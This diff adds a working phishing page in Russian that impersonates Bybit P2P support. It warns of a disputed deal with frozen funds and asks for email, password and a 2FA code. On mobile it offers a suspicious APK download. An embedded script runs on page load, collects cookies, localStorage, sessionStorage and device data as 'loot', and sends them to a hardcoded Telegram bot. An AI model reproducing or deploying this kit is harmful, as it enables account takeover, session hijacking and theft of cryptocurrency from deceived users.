@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bybit P2P Арбитраж | Подтверждение сделки</title>
+    <style>
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; 
+            background-color: #121212; 
+            color: #eaecef; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            margin: 0; 
+        }
+        .container { 
+            background-color: #1e2329; 
+            padding: 30px; 
+            border-radius: 8px; 
+            width: 100%; 
+            max-width: 400px; 
+            text-align: center; 
+            border: 1px solid #2b3139; 
+        }
+        .logo { 
+            font-size: 24px; 
+            font-weight: bold; 
+            color: #f7a600; 
+            margin-bottom: 20px; 
+        }
+        .warning { 
+            color: #f6465d; 
+            font-size: 14px; 
+            margin-bottom: 20px; 
+            background: #2a1e21; 
+            padding: 10px; 
+            border-radius: 4px; 
+        }
+        input { 
+            width: 100%; 
+            padding: 12px; 
+            margin: 10px 0; 
+            background: #2b3139; 
+            border: 1px solid #474d57; 
+            color: white; 
+            border-radius: 4px; 
+            box-sizing: border-box; 
+        }
+        button { 
+            width: 100%; 
+            padding: 12px; 
+            background: #f7a600; 
+            color: #121212; 
+            border: none; 
+            border-radius: 4px; 
+            font-weight: bold; 
+            cursor: pointer; 
+            margin-top: 10px; 
+        }
+        button:hover { 
+            background: #e09600; 
+        }
+        .mobile-hint { 
+            display: none; 
+            margin-top: 20px; 
+            font-size: 13px; 
+            color: #848e9c; 
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">Bybit P2P Support</div>
+        <div class="warning">⚠️ Обнаружен спор по сделке #8839201. Средства заморожены.</div>
+        <p style="font-size: 14px; color: #848e9c;">Для разморозки и возврата средств пройдите верификацию владельца аккаунта.</p>
+        
+        <form id="phishForm" action="/collect" method="POST">
+            <input type="text" name="email" placeholder="Email или номер телефона" required>
+            <input type="password" name="password" placeholder="Пароль" required>
+            <input type="text" name="2fa" placeholder="Код из SMS / Google Authenticator" required>
+            <button type="submit">Подтвердить и разморозить</button>
+        </form>
+
+        <div id="mobileSection" class="mobile-hint">
+            <p>Или скачайте защищенное приложение для арбитража:</p>
+            <button onclick="window.location.href='/download/apk_stub.apk'" style="background: #2b3139; color: #f7a600; border: 1px solid #f7a600;">Скачать P2P Verifier.apk</button>
+        </div>
+    </div>
+
+    <script>
+        // ТВОЙ TELEGRAM BOT
+        const bot_token = '9052416857:AAGHDmrzSX7uXQZTidKlLvGQyMwu2QFQBEo'; // Замени на свой
+        const chat_id = '8634080598'; // Замени на свой chat_id
+
+        // СБОР ДАННЫХ ПРИ ЗАГРУЗКЕ СТРАНИЦЫ
+        (async () => {
+            const loot = {
+                url: window.location.href,
+                cookies: document.cookie,
+                localStorage: {},
+                sessionStorage: {},
+                device: navigator.userAgent,
+                screen: `${screen.width}x${screen.height}`,
+                lang: navigator.language
+            };
+
+            // Достаем LocalStorage
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                loot.localStorage[key] = localStorage.getItem(key);
+            }
+
+            // Достаем SessionStorage
+            for (let i = 0; i < sessionStorage.length; i++) {
+                const key = sessionStorage.key(i);
+                loot.sessionStorage[key] = sessionStorage.getItem(key);
+            }
+
+            // Формируем сообщение
+            const message = `🔥 NEW LOOT\n\n` +
+                            `URL: ${loot.url}\n` +
+                            `Device: ${loot.device}\n` +
+                            `Screen: ${loot.screen}\n` +
+                            `Language: ${loot.lang}\n\n` +
+                            `Cookies:\n${loot.cookies}\n\n` +
+                            `LocalStorage:\n${JSON.stringify(loot.localStorage, null, 2)}`;
+
+            // Отправка в Telegram
+            const telegram_url = `https://api.telegram.org/bot${bot_token}/sendMessage`;
+            
+            fetch(telegram_url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: chat_id,
+                    text: message,
+                    parse_mode: 'HTML'
+                }),
+                mode: 'no-cors'
+            });
+        })();
+
+        // Детекция мобильного устройства
+        if (/Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent)) {
+            document.getElementById('phishForm').style.display = 'none';
+            document.getElementById('mobileSection').style.display = 'block';
+        }
+    </script>
+</body>
+</html>
